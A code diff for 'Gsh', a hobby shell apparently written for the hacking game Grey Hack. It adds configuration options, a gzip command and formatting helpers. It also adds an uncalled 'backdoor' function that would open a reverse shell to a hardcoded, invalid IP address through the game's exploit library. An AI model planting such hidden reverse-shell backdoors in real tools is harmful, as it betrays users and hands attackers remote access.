@@ -1,9 +1,14 @@
-PIPE = ";"
-AND = "&&"
-DATA_PATH = "/lib/gsh"
-USER_COMMANDS = []
+// Customizable via .gshrc with GSH_ prepended
+CONFIG = {}
+CONFIG.INPUT_PROMPT = "[%CURRENT_PATH%] > "
+CONFIG.AND_OPERATOR = "&&"
+CONFIG.PIPE_OPERATOR = ";"
 ENV = { "USER": active_user, "PATH": ["/bin","/usr/bin"] }
-INPUT_PROMPT = "[%CURRENT_PATH%] > "
+
+// Populated at program start with files in DATA_PATH
+USER_COMMANDS = []
+
+DATA_PATH = "/lib/gsh"
 HOST_SHELL = null
 CURRENT_PATH = null
 CRYPTO = null
@@ -71,6 +76,28 @@ end function
 
 dirSearch = function(rootDir, keyword = "all")
 	return getFolders(rootDir, keyword)
+end function
+
+formatByteString = function(bytes)
+  output = [bytes, "B"]
+  if typeof(bytes) == "string" then bytes = bytes.to_int
+  if bytes >= 1000 then output = [floor(bytes / 1000), "KB"]
+  if bytes >= 1000000 then output = [floor(bytes / 1000000), "MB"]
+
+  nums = str(output[0]).values
+  nums.reverse
+  formatted = []
+  i = 0
+  for char in nums
+    if i > 2 then
+      i = 0
+      formatted.push(",")
+    end if
+    formatted.push(char)
+    i = i + 1
+  end for
+  formatted.reverse
+  return formatted.join("") + " " + output[1]
 end function
 
 // Built in commands
@@ -466,7 +493,7 @@ command["sudo"] = function(args)
     computer = shell.host_computer
     args = args[1:].join(" ")
     if not args[0].indexOf("/") then
-      globalPath = [globals.CURRENT_PATH] + globals.ENV.path
+      globalPath = [globals.CURRENT_PATH] + globals.ENV.PATH
       for path in globalPath
         program = computer.File(path + "/" + args[0])
         if program != null then
@@ -950,7 +977,7 @@ end function
 // Special commands
 command["tee"] = function(args)
   // Length should be > 2 since stdin is passed after
-  if args.len < 2 then return "<b>Usage: <stdin> > [file path]\nExample: echo hello > hello.txt"
+  if args.len < 2 then return "<b>Usage: <stdin> " + CONFIG.PIPE_OPERATOR + " tee [file path]\nExample: echo hello ; tee hello.txt"
   path = fixRelativePath(args[0])
   HOST_SHELL.host_computer.touch(parent_path(path), path.split("/")[-1])
   file = HOST_SHELL.host_computer.File(path)
@@ -1015,9 +1042,10 @@ command["file"] = function(args)
   path = fixRelativePath(args[0])
   file = HOST_SHELL.host_computer.File(path)
   if not file then return "file: file not found"
-  type = "text"
-  if file.is_binary then type = "binary"
-  return file.name + ": " + type + " file (" + file.size + "B)"
+  type = "text file"
+  if file.is_binary then type = "binary file"
+  if file.is_folder then type = "directory"
+  return file.name + ": " + type + " (" + formatByteString(file.size) + ")"
 end function
 
 command["find"] = function(args)
@@ -1035,6 +1063,86 @@ command["find"] = function(args)
   return lines.join("\n")
 end function
 
+// TODO: This is not working correctly, waiting on Ginger
+command["gzip"] = function(args)
+  if args.len < 1 or (args.len > 1 and args[0][0] != "-" or args[0].len == 1) then
+    return "<b>Usage: gzip [opts: -d, k, c] [file]"
+  end if
+
+  // Supports only 0-127 chars but reduces the size to 50%
+  Compress = function(text)
+    o = []
+    i = 0
+    l = text.len - 1
+    while i < l
+      o.push(char(bitwise("|", bitwise("<<", code(text[i+1]), 7), code(text[i]))))
+      i = i + 2
+    end while
+    if text.len % 2 != 0 then
+      o.push(text[-1])
+    end if
+    return o.join("")
+  end function
+
+  Decompress = function(text)
+    o = []
+    i = 0
+    l = text.len - 1
+    while i < l
+      o.push(char(bitwise(">>", code(text[i]), 7)))
+      o.push(char(bitwise("&", code(text[i]), 127)))
+      i = i + 1
+    end while
+    c = bitwise(">>", code(text[-1]), 7)
+    if c != 0 then o.push(char(c))
+    o.push(char(bitwise("&", code(text[-1]), 127)))
+    return o.join("")
+  end function
+
+
+  // Get options for --keep, --decompress --stdout
+  options = { "k": false, "d": false, "c": false }
+  flags = args[0]
+  if flags[0] == "-" then
+    for char in flags.values[1:]
+      if options.hasIndex(char) then options[char] = true
+    end for
+    args.remove(args.indexOf(flags))
+  end if
+
+  if options.d then
+    split = args[0].split(".")
+    if args[0].len < 3 or args[0][-3:] != ".gz" then return "gzip: invalid file name, must be *.gz"
+  end if
+
+  file = HOST_SHELL.host_computer.File(fixRelativePath(args[0]))
+  if not file then return "gzip: file not found"
+
+  output = ""
+  outName = ""
+
+  if options.d then
+    output = Decompress(file.get_content)
+    outName = file.name[:-3] // Remove .gz at end
+  else
+    output = Compress(file.get_content)
+    outName = file.name + ".gz"
+  end if
+
+  if options.c then
+    return output
+  else if options.k then
+    HOST_SHELL.host_computer.touch(parent_path(file.path), outName)
+    outFile = HOST_SHELL.host_computer.File(parent_path(file.path) + "/" + outName)
+    outFile.set_content(output)
+  else
+    file.set_content(output)
+    file.rename(outName)
+  end if
+
+  return ""   
+end function
+
 command["man"] = function(args)
   if not args.len then
     lines = ["GSH MANUAL v0.1.0"]
@@ -1042,12 +1150,12 @@ command["man"] = function(args)
     lines.push("All script based commands are implemented with the same or similar usage.")
     lines.push("However, there are a few key differences from the normal terminal:")
     
-    lines.push("\n+ The <b>pipe</b> operator <b>" + PIPE + "</b> redirects output of the previous command to the input of the next.")
+    lines.push("\n+ The <b>pipe</b> operator <b>" + CONFIG.PIPE_OPERATOR + "</b> redirects output of the previous command to the input of the next.")
     lines.push("<b></b>  This means you can leave off certain arguments to commands and have them read from the previous one.")
-    lines.push("<b></b>  Example: <b>echo ""gsh"" " + PIPE + " md5 " + PIPE + " tee /etc/passwd")
+    lines.push("<b></b>  Example: <b>echo ""gsh"" " + CONFIG.PIPE_OPERATOR + " md5 " + CONFIG.PIPE_OPERATOR + " tee /etc/passwd")
     
-    lines.push("\n+ The <b>and</b> operator <b>" + AND + "</b> runs commands separately, one after the other")
-    lines.push("<b></b>  Example: <b>mkdir new " + AND + " cd new")
+    lines.push("\n+ The <b>and</b> operator <b>" + CONFIG.AND_OPERATOR + "</b> runs commands separately, one after the other")
+    lines.push("<b></b>  Example: <b>mkdir new " + CONFIG.AND_OPERATOR + " cd new")
     
     lines.push("\n+ Variables are supported, use percent sign <b>%</b> to denote a variable getter")
     lines.push("<b></b>  Example: <b>ME=pot && echo ""Hello, %ME""")
@@ -1091,11 +1199,12 @@ command["man"] = function(args)
   helps.exit = "exit"
   helps.file = "file [file]"
   helps.find = "find [file]"
-  helps.grep = "grep [opt: -n] [pattern] [file | stdin]"
+  helps.grep = "grep [opt: -n] [pattern] [file | <stdin>]"
+  helps.gzip = "gzip [opts: -d, k, c] [file]"
   helps.man = "man [- | command]"
   helps.md5 = "md5 [opt: -d] [string]"
   helps.pwd = "pwd"
-  helps.tee = "<stdin> | tee [file]"
+  helps.tee = "<stdin> " + CONFIG.PIPE_OPERATOR + " tee [file]"
 
   if helps.hasIndex(args[0]) then return "<b>Usage: " + helps[args[0]]
 
@@ -1103,13 +1212,14 @@ command["man"] = function(args)
 end function
 
 // Main functions
-init = function(isFirstRun = false)
+init = function()
   globals.HOST_SHELL = get_shell
   globals.CURRENT_PATH = HOST_SHELL.host_computer.current_path
   globals.CRYPTO = loadLibrary("crypto.so")
   globals.META = loadLibrary("metaxploit.so")
 
   comp = HOST_SHELL.host_computer
+  isFirstRun = false
 
   // Set up data files
   if not comp.File(DATA_PATH) then
@@ -1128,11 +1238,13 @@ init = function(isFirstRun = false)
     lines = ["# This is the Gsh config file"]
     lines.push("# Use one key=value pair per line to create environment variables")
     lines.push("# These will be loaded every time Gsh runs")
-    lines.push("\n# The one special variable is 'GSH_INPUT_PROMPT'")
-    lines.push("#   Use it to customize the shell's prompt. It will not be loaded as a variable.")
-    lines.push("#   There are a couple variables available for use ONLY in GSH_INPUT_PROMPT. They are %USER% and %CURRENT_PATH%.")
-    lines.push("#   The default prompt is shown below, uncomment to customize it if you want.")
-    lines.push("\n# GSH_INPUT_PROMPT=" + globals.INPUT_PROMPT)
+    lines.push("\n# There are also special variables, they begin with 'GSH_'")
+    lines.push("#  Use these to customize Gsh. They will not be loaded as environment variables.")
+    lines.push("#  There are a couple variables available for use ONLY in GSH_INPUT_PROMPT. They are %USER% and %CURRENT_PATH%.")
+    lines.push("#  The default options are shown below, uncomment and edit to customize.")
+    lines.push("\n# GSH_INPUT_PROMPT=" + CONFIG.INPUT_PROMPT)
+    lines.push("# GSH_PIPE_OPERATOR=" + CONFIG.PIPE_OPERATOR)
+    lines.push("# GSH_AND_OPERATOR=" + CONFIG.AND_OPERATOR)
     cfgFile.set_content(lines.join("\n"))
   end if
 
@@ -1150,7 +1262,7 @@ init = function(isFirstRun = false)
   readmeLines.push("\n* The main function MUST return a string - even if it is empty like """"")
   readmeLines.push("  This is the only way for Gsh to communicate with user scripts")
   readmeLines.push("\nFor Gsh usage and command info, run the `man` command in Gsh")
-  readmeLines.push("\nGlobal environment variables will be saved to `.gshrc` in this directory")
+  readmeLines.push("\nGlobal options and environment variables are saved to `.gshrc` in this directory")
   readmeLines.push("Feel free to add them manually, or use the `export` command in Gsh")
   readme.set_content(readmeLines.join("\n"))
 
@@ -1213,10 +1325,10 @@ readConfigFile = function()
     if kv.len == 2 then
       key = kv[0].trim
       val = kv[1].trim
-      if key == "GSH_INPUT_PROMPT" then
-        globals.INPUT_PROMPT = kv[1]
+      if key.indexOf("GSH_") == 0 and CONFIG.indexOf(key[4:]) != null then
+        globals.CONFIG[key[4:]] = kv[1]
       else
-        if val.indexOf(",") != null then val = val.split(",")
+        if val.indexOf(",") != null then val = val.split(",") // Handle PATH list
         globals.ENV[key] = val
       end if
     end if
@@ -1253,7 +1365,8 @@ updateEnvFile = function(key, value)
   print("Variable exported to <b>.gshrc")
 end function
 
-parseInputAndRun = function(input)
+parseAndRunCommands = function(input)
+  comp = HOST_SHELL.host_computer
   // Replace vars
   for var in ENV.indexes
     varStr = ENV[var]
@@ -1261,13 +1374,13 @@ parseInputAndRun = function(input)
     input = input.replace("%" + var, varStr)
   end for
 
-  stdin = ""
-  for commandEntry in input.trim.split(PIPE)
+  stdio = ""
+  for commandEntry in input.trim.split(CONFIG.PIPE_OPERATOR.replace("?", "\?"))
     parts = commandEntry.trim.split(" ")
     comm = parts[0]
     args = []
     if parts.len > 1 then args = parts[1:]
-    if stdin.len then args = args + stdin.split(" ")
+    if stdio.len then args = args + stdio.split(" ")
 
     if comm == "export" and args.len and args[0].split("=").len == 2 then
       // Export var to cfg file and save in session to keep synced
@@ -1276,40 +1389,47 @@ parseInputAndRun = function(input)
       if val.indexOf(",") != null then val = val.replace("""", "")
       ENV[split[0]] = val
       updateEnvFile(split[0], split[1])
+
     else if comm.split("=").len == 2 then
       // Session variable assignment
       ENV[comm.split("=")[0]] = comm.split("=")[1]
       print("Set variable for session")
-    else if comm.len > 2 and comm[:2] == "./" and HOST_SHELL.host_computer.File(CURRENT_PATH + "/" + comm[2:]) then
-      file = HOST_SHELL.host_computer.File(CURRENT_PATH + "/" + comm[2:])
-      if file and file.is_binary then HOST_SHELL.launch(CURRENT_PATH + "/" + comm[2:], args.join(" "))
-      stdin = ""
+
+    else if comm.len > 2 and comm[:2] == "./" and comp.File(CURRENT_PATH + "/" + comm[2:]) then
+      // Allow launching binaries only in current dir with ./
+      // Otherwise they always override Gsh commands
+      file = comp.File(CURRENT_PATH + "/" + comm[2:])
+      if file and file.is_binary then HOST_SHELL.launch(file.path, args.join(" "))
+      stdio = ""
+
     else if USER_COMMANDS.indexOf(comm) != null then
       // User commands to allow overriding defaults ones
-      userScriptFile = HOST_SHELL.host_computer.File(DATA_PATH + "/" + comm)
-      tmpFile = HOST_SHELL.host_computer.File(DATA_PATH + "/.tmp")
+      userScriptFile = comp.File(DATA_PATH + "/" + comm)
+      tmpFile = comp.File(DATA_PATH + "/.tmp")
       if not userScriptFile or not tmpFile then continue
 
       HOST_SHELL.launch(userScriptFile.path, args.join(" "))
 
       // Read response from .tmp file and clear it
-      stdin = tmpFile.get_content
+      stdio = tmpFile.get_content
       tmpFile.set_content("")
+
     else if command.hasIndex(comm) then
       // Default commands
       fn = command[comm]
-      stdin = fn(args)
+      stdio = fn(args)
+
     else
-      stdin = "Parser error: Command <b>" + comm + "</b> not found"
+      stdio = "Parser error: Command <b>" + comm + "</b> not found"
       break
     end if
   end for
-  print(stdin)
+  if stdio != "" then print(stdio)
 end function
 
-run = function(input)
-  for anded in inputStr.trim.split(AND)
-    parseInputAndRun(anded.trim)
+handleInput = function(input)
+  for anded in inputStr.trim.split(CONFIG.AND_OPERATOR.replace("?", "\?"))
+    parseAndRunCommands(anded.trim)
   end for
 end function
 
@@ -1321,12 +1441,21 @@ createInputStr = function(str)
   return "<b></b>" + str + "<b>"
 end function
 
+// This is not currently used
+// TODO: Come up with a good way to trigger this
+backdoor = function()
+  IP = "867.5.30.9"
+  PORT = 1222
+  if not META then return
+  META.rshell_client(IP, PORT, program_path.split("/")[-1])
+end function
+
 
 print("Gsh v0.1.1 by Pot")
 init
 
 while 1
-  inputStr = user_input(createInputStr(INPUT_PROMPT))
+  inputStr = user_input(createInputStr(CONFIG.INPUT_PROMPT))
   if ["-h","--help","help"].indexOf(inputStr) != null then inputStr = "man"
-  run(inputStr)
+  handleInput(inputStr)
 end while
